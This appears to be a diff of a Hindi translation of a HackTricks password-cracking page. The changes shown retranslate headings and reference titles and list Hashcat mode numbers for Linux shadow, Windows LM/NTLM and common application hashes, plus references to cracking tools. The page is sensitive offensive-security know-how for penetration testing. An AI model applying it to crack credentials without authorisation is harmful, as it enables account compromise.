+बड़ा बजट देने से पहले उम्मीदवारों की उपज की तुलना कम खर्च वाले नियम, मास्क और लक्ष्य-प्रशिक्षित पासों से करें। मॉडल अनुमान बनाता है; Hashcat फिर भी उन्हें हैश के विरुद्ध जाँचता है।<sup>[[13]](#references)[[14]](#references)</sup>
 
-#### Hashcat मोड
+#### <span class="translation-source-anchor" id="hashcat-modes"></span>Hashcat मोड
 
 ```bash
 hashcat --example-hashes | grep -B1 -A2 "NTLM"
 ```
 
-Cracking Linux Hashes - /etc/shadow फ़ाइल
+Linux हैश क्रैक करना - /etc/shadow फ़ाइल
 
 ```
  500 | md5crypt $1$, MD5(Unix)                          | Operating-Systems
@@ -1000,14 +1000,14 @@ Cracking Linux Hashes - /etc/shadow फ़ाइल
 1800 | sha512crypt $6$, SHA512(Unix)                    | Operating-Systems
 ```
 
-Windows Hashes को Cracking करना
+Windows हैश क्रैक करना
 
 ```
 3000 | LM                                               | Operating-Systems
 1000 | NTLM                                             | Operating-Systems
 ```
 
-सामान्य एप्लिकेशन हैश को क्रैक करना
+आम एप्लिकेशन हैश क्रैक करना
 
 ```
   900 | MD4                                              | Raw Hash
@@ -1023,21 +1023,21 @@ Windows Hashes को Cracking करना
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [GoBruteforcer के अंदर: AI-generated server defaults, कमजोर passwords और crypto-केंद्रित campaigns](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
-- [2] [John the Ripper: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
-- [3] [Hashcat के उदाहरण hashes और Microsoft Office modes](https://hashcat.net/wiki/doku.php?id=example_hashes)
-- [4] [Hashcat combinator attack](https://hashcat.net/wiki/doku.php?id=combinator_attack)
-- [5] [Credentials की estate planning](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
-- [6] [HashcatRosetta repository](https://github.com/bandrel/HashcatRosetta)
-- [7] [Hashcat debug-file implementation](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
-- [8] [Hashcat command-line help](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
-- [9] [HashcatRosetta: Password Cracking के Rosetta Stone को समझना](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
-- [10] [PCFG Cracker repository और उपयोग](https://github.com/lakiw/pcfg_cracker)
-- [11] [OMEN repository और user guide](https://github.com/RUB-SysSec/OMEN)
-- [12] [Spoonman का मूल issue और rule derivation design](https://github.com/trustedsec/hate_crack/issues/169)
-- [13] [hate_crack repository और attack documentation](https://github.com/trustedsec/hate_crack)
+- [1] [GoBruteforcer के अंदर: AI-जनित सर्वर डिफ़ॉल्ट, कमज़ोर पासवर्ड और क्रिप्टो-केंद्रित अभियान](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
+- [2] [जॉन द रिपर: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
+- [3] [Hashcat के उदाहरण हैश और Microsoft Office मोड](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [4] [Hashcat कॉम्बिनेटर हमला](https://hashcat.net/wiki/doku.php?id=combinator_attack)
+- [5] [क्रेडेंशियल की संपदा-योजना](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
+- [6] [HashcatRosetta रिपॉज़िटरी](https://github.com/bandrel/HashcatRosetta)
+- [7] [Hashcat की डिबग-फ़ाइल कार्यान्वयन](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
+- [8] [Hashcat कमांड-लाइन सहायता](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
+- [9] [HashcatRosetta: पासवर्ड क्रैकिंग के रोसेटा स्टोन को पढ़ना](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
+- [10] [PCFG Cracker रिपॉज़िटरी और उपयोग](https://github.com/lakiw/pcfg_cracker)
+- [11] [OMEN रिपॉज़िटरी और उपयोगकर्ता मार्गदर्शिका](https://github.com/RUB-SysSec/OMEN)
+- [12] [Spoonman मूल समस्या और नियम-व्युत्पत्ति डिज़ाइन](https://github.com/trustedsec/hate_crack/issues/169)
+- [13] [hate_crack रिपॉज़िटरी और हमले का दस्तावेज़ीकरण](https://github.com/trustedsec/hate_crack)
 - [14] [2.0 के बाद hate_crack में नया क्या है](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
-- [15] [hate_crack LLM destination policy](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
+- [15] [hate_crack LLM गंतव्य नीति](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [bkcrack का उपयोग](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [bkcrack known-plaintext tutorial](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [bkcrack ज्ञात-सादा-पाठ ट्यूटोरियल](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
 {{#include ../banners/hacktricks-training.md}}
